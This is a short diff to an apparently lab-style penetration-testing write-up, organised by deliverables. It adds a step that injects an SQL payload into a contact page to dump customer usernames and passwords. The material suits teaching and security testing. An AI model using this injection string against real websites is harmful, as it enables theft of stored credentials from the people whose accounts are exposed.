@@ -73,6 +73,14 @@ Hey look, we're in.
 
 <img width="1603" height="780" alt="image" src="https://github.com/user-attachments/assets/0768e587-5dc1-4380-8093-88bbff047d61" />
 
+Let's see if any other pages are vulnerable and if we can dump the database. We'll run the following on the contact page.
+```
+test', (SELECT GROUP_CONCAT(username,':',password) FROM customers), 'test', 'test', 'test')--
+```
+
+<img width="761" height="569" alt="image" src="https://github.com/user-attachments/assets/1aa1297f-68db-42c2-b5c8-cfb089e6c4b9" />
+
+
 
 ## Deliverable 3
 > Look for sensitive data that the organization wants to protect. Document how you found it and provide a screenshot of some of the data.
